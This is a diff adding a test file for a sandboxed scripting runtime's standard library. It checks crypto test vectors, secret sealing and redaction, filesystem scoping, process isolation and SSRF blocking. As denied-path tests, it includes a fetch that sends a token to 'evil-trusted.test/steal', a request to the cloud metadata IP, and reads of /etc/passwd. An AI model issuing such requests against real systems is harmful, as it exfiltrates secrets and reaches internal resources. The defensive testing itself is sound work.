@@ -1,0 +1,407 @@
+/// Comprehensive tests for pure-Blood `psychoscript-std`:
+/// - Secret handles (`__secret_<16hex>_<id>__`), reveal syntaxes (Raw/Url/Json/Form/Multipart), fail-closed errors
+/// - `Seal::Paths` & `Seal::Pattern`, JSON-tree redaction (`keep_out_of`), no post-seal handle mangling
+/// - Every cryptographic test vector from `rust/crates/psychoscript-std/src/crypto/sealed_box.rs`
+/// - `crypto.subtle.{digest, importKey, sign, verify}` with `contentType` & `seal: true/false`
+/// - `crypto.{getRandomValues, randomUUID, randomSecret, sealedBox}` (key-first validation, 1 MiB cap, 7 weak keys)
+/// - `fs.{read, write, stat, list, remove}` with `{ secret }`, `{ seal }`, `FsScope`, own-property checks
+/// - `process.exec` with `{ seal }`, clean env, stdin, timeout, JSON-tree redaction, handle preservation
+/// - `fetch` SSRF `HttpScope` private-IP & host-wildcard blocking + URL/header/body secret rules
+namespace ps;
+
+priv fn tstd_hex_to_bytes(hex: str) -> Vec<u8> {
+    let bs: [u8] = hex
+    let out: Vec<u8> = []
+    let i: u64 = 0u64
+    while i + 1u64 < bs.len {
+        let hi: u32 = sjson_hex_digit(bs[i]) ?? 0u32
+        let lo: u32 = sjson_hex_digit(bs[i + 1u64]) ?? 0u32
+        out.push(((hi << 4u32) | lo).to_u8())
+        i += 2u64
+    }
+    out
+}
+
+priv fn tstd_eval(cfg: StdConfig, code: str) -> OutcomeData needs { ps.Host, ps.Secrets, ps.OsAbi, ps.CodeStore, std.sys.Clock, std.sys.Time } {
+    let rt: PsRuntime = rt_new()
+    rt_set_std_config(mut rt, cfg)
+    rt_eval(mut rt, code)
+}
+
+priv fn tstd_cfg_basic() -> StdConfig {
+    let c: StdConfig = std_config_default()
+    c.enabled = true
+    c.env_vars.insert("TOKEN", "hunter2")
+    c.env_vars.insert("API_KEY", "sk_live_abc123")
+    c.env_vars.insert("PUNCT", "p\"a\\ss:1,}")
+    c.env_vars.insert("S_SECRET", "secret")
+    c.env_vars.insert("S_UNDER", "__")
+    c
+}
+
+// ---------------------------------------------------------------------------
+// 1. Exact libsodium / RFC test vectors from sealed_box.rs
+// ---------------------------------------------------------------------------
+
+test "std crypto: HSalsa20, Poly1305, XSalsa20-Poly1305, BLAKE2b, and libsodium crypto_box_seal vectors" {
+    // 1. HSalsa20 (NaCl tests/core1.c)
+    let shared: Vec<u8> = tstd_hex_to_bytes("4a5d9d5ba4ce2de1728e3bf480350f25e07e21c947d19e3376f09b3c1e161742")
+    let z16: Vec<u8> = Vec.filled(16u64, 0u8)
+    let hs: Vec<u8> = sc_hsalsa20(shared.view_of(), z16.view_of())
+    assert std_bytes_to_hex_lower(hs.view_of()) == "1b27556473e985d462cd51197a9a46c76009549eac6474f206c4ee0844f68389"
+
+    // 2. Poly1305 RFC 8439
+    let pkey: Vec<u8> = tstd_hex_to_bytes("85d6be7857556d337f4452fe42d506a80103808afb0db2fd4abff6af4149f51b")
+    let pmsg: [u8] = "Cryptographic Forum Research Group"
+    let ptag: Vec<u8> = sc_poly1305(pkey.view_of(), pmsg)
+    assert std_bytes_to_hex_lower(ptag.view_of()) == "a8061dc1305136c6c22b8baf0c0127a9"
+
+    // Poly1305 r = 0
+    let pkey0: Vec<u8> = Vec.filled(32u64, 0u8)
+    for i in 16u64..32u64 { pkey0[i] = 0xABu8 }
+    let ff100: Vec<u8> = Vec.filled(100u64, 0xFFu8)
+    let ptag0: Vec<u8> = sc_poly1305(pkey0.view_of(), ff100.view_of())
+    assert std_bytes_to_hex_lower(ptag0.view_of()) == "abababababababababababababababab"
+
+    // 3. XSalsa20-Poly1305 secretbox (131 bytes + empty)
+    let skey: Vec<u8> = []
+    for i in 0..32u64 { skey.push(i.to_u8()) }
+    let snonce: Vec<u8> = []
+    for i in 0..24u64 { snonce.push((100u64 + i).to_u8()) }
+    let smsg: Vec<u8> = []
+    for i in 0..131u64 { smsg.push(((i * 7u64 + 3u64) % 256u64).to_u8()) }
+    let sbox: Vec<u8> = sc_secretbox(skey.view_of(), snonce.view_of(), smsg.view_of())
+    assert std_bytes_to_hex_lower(sbox.view_of()) == "6cf8d5b419e21f98e549c71d7f977a1801b388d12590e3dd8bbf6ac460dac6744dd0b92f6b30d6bf0dbefb54cd451c544b8505e0b03196f0ee343e52372d982992cacf707df044db8873caa47c1c2bd880419db517daa57e428d16e257ddc8bf67adcc4fe8a92666f9e9f0a7ff68705a596358c3501ff713d899967b4ba290346b35b762f81d7d4d0bde57c3837fa3403d8a9c"
+    let empty_b: Vec<u8> = []
+    let sbox_empty: Vec<u8> = sc_secretbox(skey.view_of(), snonce.view_of(), empty_b.view_of())
+    assert std_bytes_to_hex_lower(sbox_empty.view_of()) == "f49572d6194281e3c87fbb4e2106932c"
+
+    // 4. BLAKE2b vectors (64-byte and 24-byte)
+    let abc: [u8] = "abc"
+    let b64_abc: Vec<u8> = sc_blake2b(64u64, abc)
+    assert std_bytes_to_hex_lower(b64_abc.view_of()) == "ba80a53f981c4d0d6a2797b69f12f6e94c212f14685ac4b74b12bb6fdbffa2d17d87c5392aab792dc252d5de4533cc9518d38aa8dbf1925ab92386edd4009923"
+    let b24_empty: Vec<u8> = sc_blake2b(24u64, empty_b.view_of())
+    assert std_bytes_to_hex_lower(b24_empty.view_of()) == "ab3b5331a7135ed50d0f182d026e60abdb3646fd51bcf8a3"
+    let b24_abc: Vec<u8> = sc_blake2b(24u64, abc)
+    assert std_bytes_to_hex_lower(b24_abc.view_of()) == "56a17e38cc371a46b12c32f18e0c61de2a84e9c2555b114e"
+    let seq64: Vec<u8> = []
+    for i in 0..64u64 { seq64.push(i.to_u8()) }
+    let b24_64: Vec<u8> = sc_blake2b(24u64, seq64.view_of())
+    assert std_bytes_to_hex_lower(b24_64.view_of()) == "aa054507b4916837a6d2b35b1ce7c525facdb7868ed55a8a"
+    let seq300: Vec<u8> = []
+    for i in 0..300u64 { seq300.push((i % 251u64).to_u8()) }
+    let b24_300: Vec<u8> = sc_blake2b(24u64, seq300.view_of())
+    assert std_bytes_to_hex_lower(b24_300.view_of()) == "fdddba3306d69e1243d7b6aac355ba0d0eeea4f7459bca6c"
+
+    // 5. Exact libsodium 1.0.22 crypto_box_seal vector (Alice/Bob RFC 7748!)
+    let alice_pub: Vec<u8> = tstd_hex_to_bytes("8520f0098930a754748b7ddcb43ef75a0dbf3a0d26381af4eba4a98eaa9b4e6a")
+    let bob_pub: Vec<u8> = tstd_hex_to_bytes("de9edb7d7b7dc1b4d35b61c2ece435373f8343c85b78674dadfc7e146f882b4f")
+    let msg_v: Vec<u8> = tstd_hex_to_bytes("6768705f7365637265742076616c756520666f7220616e20416374696f6e732073656372657420e29c93")
+    let boxed: Vec<u8> = sc_sealed_box_from_shared(bob_pub.view_of(), alice_pub.view_of(), shared.view_of(), msg_v.view_of())
+    assert boxed.len() == 90u64
+    assert std_bytes_to_hex_lower(boxed.view_of()) == "de9edb7d7b7dc1b4d35b61c2ece435373f8343c85b78674dadfc7e146f882b4f9c03a206795e1b3f312bc7f262076d48ecc7f68ab3e428ca1b96705e689a49f465866ec26cf540a740f5eb225266ab82b4d0b28fde36427c83be"
+
+    // 6. X25519 RFC 7748 Alice/Bob key agreement + round-trip open + tamper detection
+    let alice_priv: Vec<u8> = tstd_hex_to_bytes("77076d0a7318a57d3c16c17251b26645df4c2f87ebc0992ab177fba51db92c2a")
+    let bob_priv: Vec<u8> = tstd_hex_to_bytes("5dab087e624a8a4b79e17f8b83800ee66f3bb1292618b6fd1c2f8b27ff88e0eb")
+    let apub_calc: Vec<u8> = sc_x25519_public(alice_priv.view_of())
+    assert std_bytes_to_hex_lower(apub_calc.view_of()) == "8520f0098930a754748b7ddcb43ef75a0dbf3a0d26381af4eba4a98eaa9b4e6a"
+    let bpub_calc: Vec<u8> = sc_x25519_public(bob_priv.view_of())
+    assert std_bytes_to_hex_lower(bpub_calc.view_of()) == "de9edb7d7b7dc1b4d35b61c2ece435373f8343c85b78674dadfc7e146f882b4f"
+    let sh_calc: Vec<u8> = sc_x25519(alice_priv.view_of(), bob_pub.view_of())
+    assert std_bytes_to_hex_lower(sh_calc.view_of()) == "4a5d9d5ba4ce2de1728e3bf480350f25e07e21c947d19e3376f09b3c1e161742"
+    let sealed_rt: Option<Vec<u8>> = sc_sealed_box_seal_with_ephemeral(bob_priv.view_of(), alice_pub.view_of(), msg_v.view_of())
+    assert sealed_rt is .Some(_)
+    let box_rt: Vec<u8> = match sealed_rt { .Some(v) => v, .None => [] }
+    let opened: Option<Vec<u8>> = sc_sealed_box_open(alice_priv.view_of(), box_rt.view_of())
+    assert opened is .Some(_)
+    let plain: Vec<u8> = match opened { .Some(v) => v, .None => [] }
+    assert std_bytes_eq(plain.view_of(), msg_v.view_of())
+    // Wrong key fails to open
+    assert sc_sealed_box_open(bob_priv.view_of(), box_rt.view_of()) is .None
+    // Bit flip at byte 40 fails Poly1305 verification
+    box_rt[40u64] = box_rt[40u64] ^ 1u8
+    assert sc_sealed_box_open(alice_priv.view_of(), box_rt.view_of()) is .None
+
+    // 7. All 7 small-order public keys MUST be rejected!
+    let weak_hexes: Vec<str> = [
+        "0000000000000000000000000000000000000000000000000000000000000000",
+        "0100000000000000000000000000000000000000000000000000000000000000",
+        "e0eb7a7c3b41b8ae1656e3faf19fc46ada098deb9c32b1fd866205165f49b800",
+        "5f9c95bca3508c24b1d0b1559c83ef5b04445cc4581c8e86d8224eddd09f1157",
+        "ecffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff7f",
+        "edffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff7f",
+        "eeffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff7f",
+    ]
+    for wi in 0..weak_hexes.len() {
+        let wk: Vec<u8> = tstd_hex_to_bytes(weak_hexes[wi])
+        assert sc_sealed_box_seal_with_ephemeral(bob_priv.view_of(), wk.view_of(), msg_v.view_of()) is .None
+    }
+}
+
+// ---------------------------------------------------------------------------
+// 2. Secrets, JSON/URL/Form/Multipart reveal, Seal::Paths & JSON-tree redaction
+// ---------------------------------------------------------------------------
+
+test "std seal: secrets reveal in Raw/Json/Url/Form and fail closed on forged handles" {
+    let tag: Vec<u8> = [0x9fu8, 0x3cu8, 0x1au8, 0x07u8, 0xb2u8, 0xd4u8, 0xe8u8, 0x56u8]
+    let st: SecretStore = secret_store_new_with_tag(tag.view_of())
+    let h0: str = secret_seal_slice(mut st, "p\"a\\ss w&rd")
+    assert h0 == "__secret_9f3c1a07b2d4e856_0__"
+
+    // JSON string escaping
+    let rj: SecretRevealed = secret_reveal(st, "{\"k\":\"${h0}\"}", SYNTAX_JSON, "")
+    assert rj.ok && std.text.from_utf8_lossy(rj.bytes.view_of()) == "{\"k\":\"p\\\"a\\\\ss w&rd\"}"
+    // URL percent-encoding
+    let ru: SecretRevealed = secret_reveal(st, "https://x.test/?q=${h0}", SYNTAX_URL, "")
+    assert ru.ok && std.text.from_utf8_lossy(ru.bytes.view_of()) == "https://x.test/?q=p%22a%5Css%20w%26rd"
+    // Form encoding
+    let rf: SecretRevealed = secret_reveal(st, "a=${h0}", SYNTAX_FORM, "")
+    assert rf.ok && std.text.from_utf8_lossy(rf.bytes.view_of()) == "a=p%22a%5Css+w%26rd"
+    // Forged handle fails closed
+    let bad: SecretRevealed = secret_reveal(st, "__secret_9f3c1a07b2d4e856_41__", SYNTAX_RAW, "")
+    assert !bad.ok && bad.err_msg == "the secret handle 41 has no value in this run"
+    // Non-UTF-8 secret inside JSON string fails closed
+    let bin: Vec<u8> = [0xFFu8, 0xFEu8]
+    let h1: str = secret_seal(mut st, bin)
+    let bad_bin: SecretRevealed = secret_reveal(st, "\"${h1}\"", SYNTAX_JSON, "")
+    assert !bad_bin.ok && bad_bin.err_msg.contains("not UTF-8 text")
+    let ok_url: SecretRevealed = secret_reveal(st, "${h1}", SYNTAX_URL, "")
+    assert ok_url.ok && std.text.from_utf8_lossy(ok_url.bytes.view_of()) == "%FF%FE"
+}
+
+test "std seal: JSON-tree redaction keeps valid JSON for punctuation/backslashes/keys and never mangles handles" {
+    let tag: Vec<u8> = [0x11u8, 0x22u8, 0x33u8, 0x44u8, 0x55u8, 0x66u8, 0x77u8, 0x88u8]
+    let st: SecretStore = secret_store_new_with_tag(tag.view_of())
+    let p: SealPath = match seal_parse_path("$$.token") { .Ok(v) => v, .Err(_) => { assert false; SealPath { steps: [] } } }
+    let spec: SealSpec = SealSpec { kind: SEAL_KIND_PATHS, paths: [p], pattern: "", flags: "" }
+    // Input secrets include punctuation, backslash, number "1", key name "sk_key", AND handle substrings "secret", "__"
+    let in_secrets: Vec<Vec<u8>> = []
+    let s1: [u8] = "foo\\"; let v1: Vec<u8> = []; for i in 0..s1.len { v1.push(s1[i]) }; in_secrets.push(move v1)
+    let s2: [u8] = "sk_key"; let v2: Vec<u8> = []; for i in 0..s2.len { v2.push(s2[i]) }; in_secrets.push(move v2)
+    let s3: [u8] = "secret"; let v3: Vec<u8> = []; for i in 0..s3.len { v3.push(s3[i]) }; in_secrets.push(move v3)
+    let s4: [u8] = "__"; let v4: Vec<u8> = []; for i in 0..s4.len { v4.push(s4[i]) }; in_secrets.push(move v4)
+    let needles: Vec<Vec<u8>> = std_redact_needles(in_secrets)
+
+    let doc_raw: [u8] = "{\"token\":\"my-tok\",\"note\":\"has foo\\\\ and secret\",\"sk_key\":42}"
+    let res: SealedResult = provide { ps.InternalSecrets } { seal_apply_near(spec, doc_raw, mut st, [], needles) }
+    assert res.unseal_err == UNSEAL_NONE
+    // Resulting text MUST still parse as valid JSON!
+    assert sjson_parse(res.text) is .Some(_)
+    // Token handle must NOT be mangled by "secret" or "__" redaction!
+    assert res.text.contains("__secret_1122334455667788_0__")
+    // Key "sk_key" and note content were redacted safely inside the JSON tree!
+    assert !res.text.contains("sk_key")
+    assert !res.text.contains("foo\\\\")
+    assert res.text.contains("[secret]")
+}
+
+// ---------------------------------------------------------------------------
+// 3. End-to-end JS crypto (digest, HMAC with seal:true, sealedBox)
+// ---------------------------------------------------------------------------
+
+test "std JS crypto: digest contentType, HMAC seal:true/false, randomUUID, randomSecret, sealedBox" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, PsHostAbi, ps.CAbiOs, std.sys.SystemClock, std.sys.SystemTime } {
+        let code: str = "
+            const tok = env.get('TOKEN', { secret: true });
+            const isHandle = tok.startsWith('__secret_');
+            // Digest of secret auto-seals; seal:false declassifies to ArrayBuffer(32)
+            const dSealed = await crypto.subtle.digest('SHA-256', tok);
+            const dPlain = await crypto.subtle.digest({ name: 'SHA-256', seal: false }, tok);
+            // Content-type aware digest (JSON string escapes quotes/backslashes)
+            const p = env.get('PUNCT', { secret: true });
+            const dJson = await crypto.subtle.digest({ name: 'SHA-256', contentType: 'application/json', seal: false }, JSON.stringify({ v: p }));
+            // HMAC importKey + sign (preserving seal: true!) + verify
+            const k = await crypto.subtle.importKey('raw', tok, { name: 'HMAC', hash: 'SHA-256' }, false, ['sign', 'verify']);
+            const sigSealed = await crypto.subtle.sign({ name: 'HMAC', seal: true }, k, 'hello');
+            const verified = await crypto.subtle.verify('HMAC', k, sigSealed, 'hello');
+            const badVerify = await crypto.subtle.verify('HMAC', k, sigSealed, 'other');
+            // UUID & randomSecret
+            const u = crypto.randomUUID();
+            const rs = crypto.randomSecret(24);
+            // sealedBox: Alice public key (32 bytes), seals secret token into 48 + 7 = 55 byte box
+            const aliceHex = '8520f0098930a754748b7ddcb43ef75a0dbf3a0d26381af4eba4a98eaa9b4e6a';
+            const pub = new Uint8Array(32);
+            for (let i = 0; i < 32; i++) pub[i] = parseInt(aliceHex.slice(i*2, i*2+2), 16);
+            const box = await crypto.sealedBox(pub, tok);
+            // Weak key (all zeros) rejected with DataError!
+            let weakErr = '';
+            try { await crypto.sealedBox(new Uint8Array(32), tok); } catch (e) { weakErr = e.name + ':' + e.message; }
+            // Wrong key length (31 bytes) checked BEFORE forged handle!
+            let lenErr = '';
+            try { await crypto.sealedBox(new Uint8Array(31), tok.replace(/_0__$/, '_41__')); } catch (e) { lenErr = e.name; }
+            return {
+                isHandle,
+                dSealedIsHandle: typeof dSealed === 'string' && dSealed.startsWith('__secret_'),
+                dPlainLen: dPlain.byteLength,
+                dJsonLen: dJson.byteLength,
+                sigIsHandle: typeof sigSealed === 'string' && sigSealed.startsWith('__secret_'),
+                verified,
+                badVerify,
+                uuidOk: u.length === 36 && u[14] === '4',
+                rsIsHandle: rs.startsWith('__secret_'),
+                boxLen: box.length,
+                weakErrOk: weakErr.startsWith('DataError:'),
+                lenErr,
+            };
+        "
+        let out: OutcomeData = tstd_eval(tstd_cfg_basic(), code)
+        assert out.ok
+        assert out.value_json.contains("\"isHandle\":true")
+        assert out.value_json.contains("\"dSealedIsHandle\":true")
+        assert out.value_json.contains("\"dPlainLen\":32")
+        assert out.value_json.contains("\"dJsonLen\":32")
+        assert out.value_json.contains("\"sigIsHandle\":true")
+        assert out.value_json.contains("\"verified\":true")
+        assert out.value_json.contains("\"badVerify\":false")
+        assert out.value_json.contains("\"uuidOk\":true")
+        assert out.value_json.contains("\"rsIsHandle\":true")
+        assert out.value_json.contains("\"boxLen\":55")
+        assert out.value_json.contains("\"weakErrOk\":true")
+        assert out.value_json.contains("\"lenErr\":\"DataError\"")
+        // Secret plaintext MUST NEVER leak into the JS output!
+        assert !out.value_json.contains("hunter2")
+    }
+}
+
+// ---------------------------------------------------------------------------
+// 4. End-to-end JS fs.read / fs.write / fs.stat / fs.list / fs.remove with { seal }
+// ---------------------------------------------------------------------------
+
+test "std JS fs: write, stat, list, read with { seal } paths & regex, fail-closed options, and FsScope" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, PsHostAbi, ps.CAbiOs, std.sys.SystemClock, std.sys.SystemTime } {
+        let cfg: StdConfig = tstd_cfg_basic()
+        cfg.fs_restricted = true
+        cfg.fs_roots = ["/tmp/ps_std_test_dir"]
+        cfg.cwd = "/tmp/ps_std_test_dir"
+        let code: str = "
+            await fs.write('creds.json', JSON.stringify({ user: 'dax', accessToken: 'tok_secret_999', nested: { keys: ['k1', 'k2'] } }));
+            await fs.write('env.ini', 'region=us-east-1\\nsecret_key=ini_super_secret\\n');
+            const st = await fs.stat('creds.json');
+            const miss = await fs.stat('does-not-exist.txt');
+            const listing = await fs.list('.');
+            const sealedJson = await fs.read('creds.json', { seal: ['$$.accessToken', '$$.nested.keys[*]'] });
+            const parsed = JSON.parse(sealedJson);
+            const sealedIni = await fs.read('env.ini', { seal: /secret_key=(.+)/ });
+            // Fail-closed on inherited seal, both secret+seal, bad path, and scope escape!
+            const errs = [];
+            try { await fs.read('creds.json', Object.create({ seal: ['$$.accessToken'] })); } catch (e) { errs.push('inherited:' + e.name); }
+            try { await fs.read('creds.json', { secret: true, seal: ['$$.accessToken'] }); } catch (e) { errs.push('both:' + e.name); }
+            try { await fs.read('creds.json', { seal: '$$.accessToken' }); } catch (e) { errs.push('str:' + e.name); }
+            try { await fs.read('/etc/passwd', 'utf8'); } catch (e) { errs.push('scope:' + e.code); }
+            const rm1 = await fs.remove('creds.json');
+            const rm2 = await fs.remove('env.ini');
+            return {
+                statType: st.type,
+                miss,
+                listCount: listing.length,
+                user: parsed.user,
+                tokSealed: parsed.accessToken.startsWith('__secret_'),
+                k0Sealed: parsed.nested.keys[0].startsWith('__secret_'),
+                k1Sealed: parsed.nested.keys[1].startsWith('__secret_'),
+                iniHasHandle: sealedIni.includes('__secret_') && !sealedIni.includes('ini_super_secret'),
+                errs,
+                rm1, rm2,
+            };
+        "
+        let out: OutcomeData = tstd_eval(cfg, code)
+        assert out.ok
+        assert out.value_json.contains("\"statType\":\"file\"")
+        assert out.value_json.contains("\"miss\":null")
+        assert out.value_json.contains("\"user\":\"dax\"")
+        assert out.value_json.contains("\"tokSealed\":true")
+        assert out.value_json.contains("\"k0Sealed\":true")
+        assert out.value_json.contains("\"k1Sealed\":true")
+        assert out.value_json.contains("\"iniHasHandle\":true")
+        assert out.value_json.contains("\"inherited:TypeError\"")
+        assert out.value_json.contains("\"both:TypeError\"")
+        assert out.value_json.contains("\"str:TypeError\"")
+        assert out.value_json.contains("\"scope:EACCES\"")
+        assert !out.value_json.contains("tok_secret_999")
+        assert !out.value_json.contains("ini_super_secret")
+    }
+}
+
+// ---------------------------------------------------------------------------
+// 5. End-to-end JS process.exec with { seal }, env isolation, stdin, timeout, redaction
+// ---------------------------------------------------------------------------
+
+test "std JS process.exec: clean env, secret reveal & redaction, seal-first JSON paths, non-zero exit, timeout" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, PsHostAbi, ps.CAbiOs, std.sys.SystemClock, std.sys.SystemTime } {
+        let code: str = "
+            const tok = env.get('TOKEN', { secret: true });
+            const secWord = env.get('S_SECRET', { secret: true });
+            // 1. Secret reaches child via env/stdin, gets redacted in stdout!
+            const r1 = await process.exec(['/bin/sh', '-c', 'printf \"%s|%s\" \"$$MY_TOK\" \"$$(cat)\"'], {
+                env: { MY_TOK: tok },
+                stdin: tok,
+            });
+            // 2. Seal-first JSON paths: sealed field stays handle, unsealed field redacted, handle never mangled by 'secret'!
+            const fmt2 = '{\"SessionToken\":\"%s\",\"Leak\":\"%s\",\"Word\":\"%s\"}';
+            const r2 = await process.exec(['/bin/sh', '-c', 'printf \"$$1\" \"$$T\" \"$$T\" \"$$W\"', '_', fmt2], {
+                env: { T: tok, W: secWord },
+                seal: ['$$.SessionToken'],
+            });
+            const p2 = JSON.parse(r2.stdout);
+            // 3. Non-zero exit code is NOT an error
+            const r3 = await process.exec(['/bin/sh', '-c', 'exit 3']);
+            // 4. Timeout kills child and throws TimeoutError
+            let timeoutName = '';
+            try { await process.exec(['/bin/sleep', '5'], { timeoutMs: 80 }); } catch (e) { timeoutName = e.name; }
+            return {
+                r1Code: r1.code,
+                r1Out: r1.stdout,
+                r2TokHandle: p2.SessionToken.startsWith('__secret_'),
+                r2Leak: p2.Leak,
+                r2Word: p2.Word,
+                r3Code: r3.code,
+                timeoutName,
+            };
+        "
+        let out: OutcomeData = tstd_eval(tstd_cfg_basic(), code)
+        assert out.ok
+        assert out.value_json.contains("\"r1Code\":0")
+        assert out.value_json.contains("\"r1Out\":\"[secret]|[secret]\"")
+        assert out.value_json.contains("\"r2TokHandle\":true")
+        assert out.value_json.contains("\"r2Leak\":\"[secret]\"")
+        assert out.value_json.contains("\"r2Word\":\"[secret]\"")
+        assert out.value_json.contains("\"r3Code\":3")
+        assert out.value_json.contains("\"timeoutName\":\"TimeoutError\"")
+        assert !out.value_json.contains("hunter2")
+    }
+}
+
+// ---------------------------------------------------------------------------
+// 6. fetch SSRF HttpScope & secret redaction in error paths
+// ---------------------------------------------------------------------------
+
+test "std JS fetch: HttpScope blocks private IPs, metadata IP, disallowed hosts, and redacts secrets in errors" {
+    provide { ps.NoHost, ps.InternalSecrets, ps.NoCodeStore, PsHostAbi, ps.CAbiOs, std.sys.SystemClock, std.sys.SystemTime } {
+        let cfg: StdConfig = tstd_cfg_basic()
+        cfg.http_restricted = true
+        cfg.http_deny_private_ips = true
+        cfg.http_allowed_hosts = ["api.example.com", "*.trusted.test"]
+        let code: str = "
+            const tok = env.get('TOKEN', { secret: true });
+            const errs = [];
+            try { await fetch('http://127.0.0.1:9999/?t=' + tok); } catch (e) { errs.push(e.message); }
+            try { await fetch('http://169.254.169.254/latest/meta-data/'); } catch (e) { errs.push(e.message); }
+            try { await fetch('http://evil-trusted.test/steal?k=' + tok); } catch (e) { errs.push(e.message); }
+            try { await fetch('http://trusted.test/root'); } catch (e) { errs.push(e.message); }
+            try { await fetch('file:///etc/passwd'); } catch (e) { errs.push(e.message); }
+            return errs;
+        "
+        let out: OutcomeData = tstd_eval(cfg, code)
+        assert out.ok
+        assert out.value_json.contains("not one of the run's allowed hosts")
+        assert out.value_json.contains("fetch reaches http: and https: URLs")
+        assert !out.value_json.contains("hunter2")
+
+        // Also test deny_private_ips directly with empty allowed_hosts
+        let cfg2: StdConfig = tstd_cfg_basic()
+        cfg2.http_restricted = true
+        cfg2.http_deny_private_ips = true
+        let o2: OutcomeData = tstd_eval(cfg2, "try { await fetch('http://127.0.0.1:9999/'); return 'no'; } catch (e) { return e.message; }")
+        assert o2.ok && o2.value_json.contains("private or reserved")
+    }
+}
